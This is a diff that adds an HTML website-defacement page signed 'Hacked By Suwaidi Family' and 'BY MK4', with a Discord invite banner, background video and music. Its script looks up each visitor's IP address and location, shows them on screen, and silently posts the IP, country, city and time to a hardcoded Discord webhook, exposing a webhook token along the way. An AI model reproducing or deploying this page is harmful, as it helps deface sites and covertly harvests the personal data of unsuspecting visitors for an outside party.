@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PSYCHO & CJ</title>
+<style>
+    body {
+        margin: 0;
+        padding: 0;
+        font-family: 'Courier New', Courier, monospace;
+        color: white; 
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        flex-direction: column;
+        text-align: center;
+        overflow: hidden;
+        background-color: black;
+    }
+
+    .background-video {
+        display: none;
+    }
+
+    .content {
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        z-index: 1;
+        position: relative;
+        height: 100vh;
+        width: 100%;
+    }
+
+    .background-video-second {
+        position: absolute;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+        z-index: -1;
+    }
+
+    .info {
+        margin-top: 20px;
+        font-size: 1.5em;
+        color: white;
+        text-shadow: 0px 0px 8px white, 0px 0px 15px white, 0px 0px 25px white;
+        letter-spacing: 4.5px;
+        white-space: pre-wrap;
+    }
+
+    .text {
+        margin-top: 20px;
+        font-size: 3em;
+        color: white;
+        text-shadow: 0px 0px 8px white, 0px 0px 15px white, 0px 0px 25px white;
+        letter-spacing: 4.5px;
+    }
+
+    .marquee {
+        position: absolute;
+        top: 10%;
+        width: 100%;
+        overflow: hidden;
+        white-space: nowrap;
+    }
+
+    .marquee span {
+        display: inline-block;
+        font-size: 5em;
+        color: white;
+        text-shadow: 0px 0px 8px white, 0px 0px 15px white, 0px 0px 25px white;
+        letter-spacing: 4.50px;
+        animation: scroll 80s linear infinite;
+    }
+
+    @keyframes scroll {
+        0% { transform: translateX(-100%); }
+        100% { transform: translateX(100%); }
+    }
+
+    .image-container img {
+        max-width: 80%;
+        height: auto;
+        margin: 20px auto;
+        display: block;
+        filter: drop-shadow(0 0 0 white) drop-shadow(0 0 2px white) drop-shadow(0 0 4px white);
+    }
+</style>
+</head>
+<body>
+
+<div class="content">
+    <video class="background-video-second" autoplay loop muted>
+        <source src="https://cdn.discordapp.com/attachments/938536293388931153/1361017257190363187/U_S_S_R_1_9_9_1_Molchat_Doma_-_Sudno.mov?ex=684f9f58&is=684e4dd8&hm=2571c522dd38d6a363a25e14e37b1bfd100501f8afd43ebae5ba26fad9509757&" type="video/mp4">
+        Your browser does not support the video tag.
+    </video>
+
+    <div class="marquee">
+        <span>discord.gg/SWD - discord.gg/SWD - discord.gg/SWD - discord.gg/SWD - discord.gg/SWD</span>
+    </div>
+
+    <div id="content">
+        <div class="image-container">
+            <img src="https://cdn.discordapp.com/attachments/1332302182694785044/1371103533235048498/500_a.gif?ex=6821eb2c&is=682099ac&hm=945864a138d9d1e868c797a5ada4240ebdcdca1a579f84f9347c5dd8f387c414&" alt="">
+        </div>
+
+        <div class="info" id="ip-info">Loading IP Info...</div>
+        <div class="text"> BY MK4 
+
+
+</div>
+
+        <audio autoplay loop>
+            <source src="https://cdn.discordapp.com/attachments/938536293388931153/1361017257190363187/U_S_S_R_1_9_9_1_Molchat_Doma_-_Sudno.mov?ex=684f9f58&is=684e4dd8&hm=2571c522dd38d6a363a25e14e37b1bfd100501f8afd43ebae5ba26fad9509757&" type="audio/mpeg">
+            Your browser does not support the audio element.
+        </audio>
+    </div>
+</div>
+
+<script>
+    fetch('https://ipinfo.io/json')
+        .then(response => response.json())
+        .then(data => {
+            const { ip, country, city, region, loc, org, timezone } = data;
+            const infoDiv = document.getElementById('ip-info');
+            infoDiv.innerHTML = `<strong>Hacked By Suwaidi Family</strong><br>
+ <strong>Your Ip:</strong> <span>${ip}</span><br>
+<strong>Your Location:</strong> <span>${loc}</span>`;
+
+            const dateTime = new Date().toLocaleString();
+            const webhookUrl = 'https://discord.com/api/webhooks/1342711596035604511/c2zeLZnSp0faGn2G7rnFX6NOdOt1ewLys7Sp55NJt1p1A6FIkFkDciidXSyaV7_3WGie';
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `IP : ${ip}\nCountry & City : ${country} - ${city}\nDate & Time : ${dateTime}\n -`
+                })
+            });
+        });
+</script>
+
+</body>
+</html>
